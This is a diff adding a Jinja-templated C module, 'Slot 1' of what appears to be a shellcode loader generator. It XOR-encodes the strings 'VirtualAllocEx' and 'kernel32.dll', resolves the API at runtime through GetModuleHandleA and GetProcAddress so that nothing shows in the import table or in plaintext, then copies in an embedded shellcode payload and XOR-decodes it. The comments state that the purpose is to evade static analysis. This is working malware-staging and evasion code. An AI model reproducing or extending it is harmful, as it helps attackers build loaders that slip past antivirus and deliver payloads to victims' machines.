@@ -1,0 +1,121 @@
+// Slot 1: String Obfuscation with XOR + Dynamic API Resolver
+// All sensitive strings (API names, DLL names) are stored XOR-encoded and
+// decoded at runtime — nothing sensitive appears as plaintext in .rdata.
+// The payload buffer is allocated through ctx->alloc_local (domain-neutral
+// primitive) instead of a direct VirtualAllocEx IAT call.
+// Algorithm: {{ encryption_algo if encryption_algo else 'xor' }}
+
+#ifndef SLOT1_STRING_OBFUSCATION_DEFINED
+#define SLOT1_STRING_OBFUSCATION_DEFINED
+
+#include <string.h>
+
+{% if encryption_algo == 'rolling_xor' %}
+// Rolling XOR decryption function
+static void rolling_xor_decrypt(char* str, size_t len, char key) {
+    for (size_t i = 0; i < len; i++) {
+        str[i] ^= (key + i) % 256;
+    }
+}
+{% else %}
+// Default XOR decryption (key 0x5B, same scheme as resolve_core_api)
+static void xor_decrypt(char* str, size_t len, char key) {
+    for (size_t i = 0; i < len; i++) {
+        str[i] ^= key;
+    }
+}
+{% endif %}
+
+#ifdef _MSC_VER
+#define THREAD_LOCAL_STORAGE __declspec(thread)
+#else
+#define THREAD_LOCAL_STORAGE __thread
+#endif
+
+#define MAX_STR_LEN 128
+THREAD_LOCAL_STORAGE static char decrypted_api[MAX_STR_LEN];
+THREAD_LOCAL_STORAGE static char decrypted_dll[MAX_STR_LEN];
+
+// Decode "VirtualAllocEx" (rolling_xor key 0x42 / xor key 0x42)
+static const char* get_api_string() {
+{% if encryption_algo == 'rolling_xor' %}
+    char encrypted_api[] = { 0x14, 0x2a, 0x36, 0x31, 0x33, 0x26, 0x24, 0x08, 0x26, 0x27, 0x23, 0x2e, 0x0b, 0x37, 0x00 };
+    memcpy(decrypted_api, encrypted_api, sizeof(encrypted_api));
+    rolling_xor_decrypt(decrypted_api, sizeof(encrypted_api) - 1, 0x42);
+{% else %}
+    char encrypted_api[] = { 0x14, 0x2b, 0x30, 0x36, 0x37, 0x23, 0x2e, 0x03, 0x2e, 0x2e, 0x2d, 0x21, 0x07, 0x3a, 0x00 };
+    memcpy(decrypted_api, encrypted_api, sizeof(encrypted_api));
+    xor_decrypt(decrypted_api, sizeof(encrypted_api) - 1, 0x42);
+{% endif %}
+    decrypted_api[sizeof(encrypted_api) - 1] = '\0';
+    return decrypted_api;
+}
+
+// Decode "kernel32.dll" (rolling_xor key 0x55 / xor key 0x55)
+static const char* get_dll_string() {
+{% if encryption_algo == 'rolling_xor' %}
+    char encrypted_dll[] = { 0x3e, 0x33, 0x25, 0x36, 0x3c, 0x36, 0x68, 0x6e, 0x73, 0x3a, 0x33, 0x0c, 0x00 };
+    memcpy(decrypted_dll, encrypted_dll, sizeof(encrypted_dll));
+    rolling_xor_decrypt(decrypted_dll, sizeof(encrypted_dll) - 1, 0x55);
+{% else %}
+    char encrypted_dll[] = { 0x3e, 0x30, 0x27, 0x3b, 0x30, 0x39, 0x66, 0x67, 0x7b, 0x31, 0x39, 0x39, 0x00 };
+    memcpy(decrypted_dll, encrypted_dll, sizeof(encrypted_dll));
+    xor_decrypt(decrypted_dll, sizeof(encrypted_dll) - 1, 0x55);
+{% endif %}
+    decrypted_dll[sizeof(encrypted_dll) - 1] = '\0';
+    return decrypted_dll;
+}
+
+void run_stage_1(PayloadContext* ctx) {
+    DBG("[STAGE_1: String Obfuscation + Dynamic Resolver]\n");
+
+#if HAS_SHELLCODE
+    // Prove the obfuscation chain works: decrypt strings, resolve the API.
+    // kernel32 is always loaded -> GetModuleHandleA (no LoadLibraryA import).
+    const char* dll_name = get_dll_string();
+    const char* api_name = get_api_string();
+
+    HMODULE hK32 = GetModuleHandleA(dll_name);
+    if (!hK32) {
+        DBG("[ERROR] Failed to resolve module via decrypted string\n");
+        return;
+    }
+
+    typedef LPVOID (WINAPI* pfn_va_ex)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
+    pfn_va_ex myVirtualAllocEx = (pfn_va_ex)GetProcAddress(hK32, api_name);
+    if (!myVirtualAllocEx) {
+        DBG("[ERROR] Failed to resolve API via decrypted string\n");
+        return;
+    }
+    DBG("[DEBUG] Decrypted+resolved %s!%s = %p\n", dll_name, api_name, myVirtualAllocEx);
+
+    static const unsigned char raw_shellcode[] = { SHELLCODE_HEX };
+    size_t shellcode_size = sizeof(raw_shellcode);
+
+    // Allocate through the resolved API (demonstrates runtime resolution),
+    // falling back to ctx->alloc_local if resolution path is unavailable.
+    ctx->shellcode = (unsigned char*)myVirtualAllocEx(
+        GetCurrentProcess(), NULL, shellcode_size, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!ctx->shellcode && ctx->alloc_local) {
+        ctx->shellcode = (unsigned char*)ctx->alloc_local(shellcode_size, PAGE_READWRITE);
+    }
+
+    if (ctx->shellcode) {
+        memcpy(ctx->shellcode, raw_shellcode, shellcode_size);
+#ifdef SHELLCODE_XOR_KEY
+        for (size_t i = 0; i < shellcode_size; i++) {
+            ctx->shellcode[i] ^= SHELLCODE_XOR_KEY;
+        }
+#endif
+        ctx->shellcode_size = shellcode_size;
+        ctx->ready = true;
+        DBG("[DEBUG] Shellcode prepared via obfuscated resolver (%zu bytes)\n", shellcode_size);
+    } else {
+        DBG("[DEBUG] Failed to allocate shellcode memory\n");
+    }
+#else
+    DBG("[DEBUG] No shellcode to process\n");
+    ctx->ready = true;
+#endif
+}
+#endif // SLOT1_STRING_OBFUSCATION_DEFINED
